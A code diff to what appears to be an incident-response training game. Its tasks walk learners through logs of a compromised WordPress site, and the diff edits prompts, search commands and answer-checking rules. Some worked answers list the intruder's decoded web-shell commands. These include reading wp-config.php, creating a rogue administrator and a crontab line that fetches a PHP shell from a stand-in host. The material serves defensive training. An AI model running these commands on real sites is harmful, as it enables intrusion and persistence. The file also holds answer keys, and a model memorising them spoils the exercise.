@@ -130,7 +130,7 @@ export const PLUGIN_NIGHT_M2: MissionTask = {
   steps: [
     {
       kind: "fields", id: "shell", xp: 35,
-      prompt: "What is the **web shell's path** on the site, how did it show itself in the access log, and which **addresses** belong to the attacker (everyone who used the exploit or the shell)?",
+      prompt: "What is the **web shell's path** on the site, how did it show itself in the access log, and which **addresses** belong to the operator who got in (the address whose upload succeeded and every address that requested the uploaded file)?",
       fields: [
         {
           id: "path", label: "Web shell path (URL path or file path)", format: "text",
@@ -171,10 +171,10 @@ export const PLUGIN_NIGHT_M2: MissionTask = {
     },
     {
       kind: "fields", id: "commands", xp: 35,
-      prompt: "The operator passed each command URL-encoded in the query string. Decode them: **how many** commands ran, what was the **first**, which **file** did they read to get the database password, and which command was **killed** before it finished?",
+      prompt: "The operator passed each command URL-encoded in the query string. Decode them: **how many** commands were **sent** through the shell, what was the **first**, which **file** did they read to get the database password, and which command was **killed** before it finished?",
       fields: [
         {
-          id: "count", label: "Commands run through the shell", format: "int", accept: ["12"], tolerance: 0,
+          id: "count", label: "Commands sent through the shell", format: "int", accept: ["12"], tolerance: 0,
           coach: "Count the requests to the shell that carry a ?c= parameter.",
           traps: [
             { value: "13", say: "13 includes the exploit tool's test call at 02:41:55, which carried no command (that is why PHP logged an undefined key on line 3)." },
@@ -198,8 +198,8 @@ export const PLUGIN_NIGHT_M2: MissionTask = {
         },
       ],
       hint: "In a URL, %20 is a space, %2F a slash, %22 a double quote, %3A a colon, %7C a pipe, %2A an asterisk, %2B a plus. sed can turn them back. The PHP-FPM log records requests it had to kill, with their query string.",
-      where: "`grep 'img-cache-5c1e.php?c=' var/log/nginx/access.log | awk '{print $4, $9, $7}' | sed -e 's/[^ ]*c=//' -e 's/%20/ /g' -e 's/%2F/\\//g' -e 's/%22/\"/g' -e 's/%3A/:/g' -e 's/%7C/|/g' -e 's/%2A/*/g' -e 's/%2B/+/g'`. Then `cat var/log/php8.1-fpm.log`.",
-      try: ["grep -c 'img-cache-5c1e.php?c=' var/log/nginx/access.log", "grep 'img-cache-5c1e.php' var/log/nginx/access.log | head -3", "grep -v NOTICE var/log/php8.1-fpm.log"],
+      where: "`grep 'uploads/.*\\.php?c=' var/log/nginx/access.log | awk '{print $4, $9, $7}' | sed -e 's/[^ ]*c=//' -e 's/%20/ /g' -e 's/%2F/\\//g' -e 's/%22/\"/g' -e 's/%3A/:/g' -e 's/%7C/|/g' -e 's/%2A/*/g' -e 's/%2B/+/g'`. Then `cat var/log/php8.1-fpm.log`.",
+      try: ["grep -c 'uploads/.*\\.php?c=' var/log/nginx/access.log", "grep 'uploads/.*\\.php' var/log/nginx/access.log | head -3", "grep -v NOTICE var/log/php8.1-fpm.log"],
       worked: "```\nid\nuname -a\nls -la /var/www/rs-marketing\ncat /var/www/rs-marketing/wp-config.php\nwhich wp\nwp user list --role=administrator --path=/var/www/rs-marketing\nwp user create stack-support stack.support@mailbox-relay.example --role=administrator --user_pass=... --path=/var/www/rs-marketing\nfind / -name \"*.sql\" -size +1M        <- 502 at 03:08:41\nls -la /var/www/rs-marketing/wp-content/themes/rocketstack-marketing\ntouch -r .../header.php .../footer.php\necho \"*/15 * * * * curl -fsS http://static-cdn-node.example/k.txt -o .../img-cache-5c1e.php\" | crontab -\ncrontab -l\n```\n**12** commands; the first was **id**; **wp-config.php** gave them the database password; **find** (searching the whole disk for large .sql files) ran past `request_terminate_timeout = 30s`, so PHP-FPM killed the worker: `execution timed out (37.412806 sec), terminating`, and nginx logged `upstream prematurely closed connection` and a 502.",
       debrief: "Commands run through a web shell never pass through an interactive shell, so there is no bash history for www-data (its home, /var/www, has none). The query string in the access log, the PHP-FPM log and the side effects on disk are the record. Here the operator read the database password, created an administrator with WP-CLI, prepared the theme edit, hid a file time and planted a cron job: every later step in this case is in that list.",
     },
@@ -247,8 +247,8 @@ export const PLUGIN_NIGHT_M3: MissionTask = {
         },
       ],
       hint: "WP-CLI lists users with user_registered and roles. Login: POST /wp-login.php with status 302. The usermeta of the account (session_tokens) stores the login time as a Unix timestamp, with the IP and the browser.",
-      where: "`wp --path=var/www/rs-marketing user list --role=administrator`, then `grep 'POST /wp-login.php' var/log/nginx/access.log | awk '$9 == 302'`. Check with `wp --path=var/www/rs-marketing user meta list stack-support --keys=session_tokens --unserialize` and `date -d @EPOCH`.",
-      try: ["wp --path=var/www/rs-marketing user list", "grep -c 'POST /wp-login.php' var/log/nginx/access.log", "grep stack-support db/rs_wordpress-excerpt.sql | head -3"],
+      where: "`wp --path=var/www/rs-marketing user list --role=administrator`, then `grep 'POST /wp-login.php' var/log/nginx/access.log | awk '$9 == 302'`. Check with `wp --path=var/www/rs-marketing user meta list <the account> --keys=session_tokens --unserialize` and `date -d @EPOCH`.",
+      try: ["wp --path=var/www/rs-marketing user list", "grep -c 'POST /wp-login.php' var/log/nginx/access.log", "wp --path=var/www/rs-marketing user list --role=administrator --fields=user_login,user_registered"],
       worked: "```\n$ wp --path=var/www/rs-marketing user list --role=administrator\n| 9  | stack-support   | stack-support       | stack.support@mailbox-relay.example | 2026-11-23 03:04:37 | administrator |\n$ grep 'POST /wp-login.php' var/log/nginx/access.log | awk '$9 == 302'\n203.0.113.140 - - [23/Nov/2026:03:12:58 +0000] \"POST /wp-login.php HTTP/2.0\" 302 0 ...Firefox/132.0\"\n198.51.100.24 - - [23/Nov/2026:08:31:22 +0000] \"POST /wp-login.php HTTP/2.0\" 302 0 ...\n```\n**stack-support**, created **03:04:37 UTC** (the `wp user create` command finished at 03:04:38 in the access log), first login **03:12:58 UTC** from 203.0.113.140 in Firefox. Its session_tokens hold the same login time (1795403578), the same IP and the same browser; its password hash is the new `$wp$2y$` format, and it already dismissed the theme editor's warning.",
       debrief: "The account was made from the command line, not from the Users screen, so there is no POST to user-new.php to find: only the shell request and the database row. Its name sounds like a vendor's support login and its email sits on an outside mail relay. Three sources agree to the second (the query string, user_registered, session_tokens), which is what makes it a finding rather than a guess.",
     },
@@ -371,7 +371,7 @@ export const PLUGIN_NIGHT_M4: MissionTask = {
           id: "persistence", label: "What they left behind", maxWords: 60, placeholder: "Every way back in",
           checks: [
             { label: "Names the cron backdoor", anyOf: ["crontab", "cron"] },
-            { label: "Names the rogue administrator", anyOf: ["stack-support", "administrator", "admin account"] },
+            { label: "Names the rogue administrator", anyOf: ["stack-support"] },
             { label: "Names the shell file", anyOf: ["img-cache", "web shell", "webshell"] },
           ],
         },
@@ -389,10 +389,10 @@ export const PLUGIN_NIGHT_M4: MissionTask = {
           checks: [
             { label: "Removes the crontab before the shell", anyOf: ["re:cron[^.]{0,120}(then|before|first)[^.]{0,80}(shell|img-cache|php)", "re:(first|1\\.|1\\))[^.]{0,40}cron"] },
             { label: "Deletes the rogue administrator and its sessions", anyOf: ["stack-support"] },
-            { label: "Restores footer.php", anyOf: ["footer.php", "footer"] },
-            { label: "Updates the plugin (2.4.2) or removes it", anyOf: ["2.4.2", "update", "upgrade", "patch", "remove the plugin", "deactivate"] },
+            { label: "Restores footer.php", anyOf: ["footer.php"] },
+            { label: "Updates the plugin (2.4.2) or removes it", anyOf: ["2.4.2", "update starboard", "remove starboard", "deactivate starboard", "re:(update|upgrade|patch|remove|deactivate)[^.]{0,30}(plugin|starboard)"] },
             { label: "Rotates the database password and keys read from wp-config.php", anyOf: ["rotate", "wp-config", "database password", "db password", "salts"] },
-            { label: "Stops PHP running from uploads", anyOf: ["uploads"] },
+            { label: "Stops PHP running from uploads", anyOf: ["re:(deny|block|disable|stop|prevent)[^.]{0,40}(php|execution)[^.]{0,40}uploads", "re:uploads[^.]{0,40}(deny|no php|noexec|disable php|block php)"] },
           ],
         },
       ],
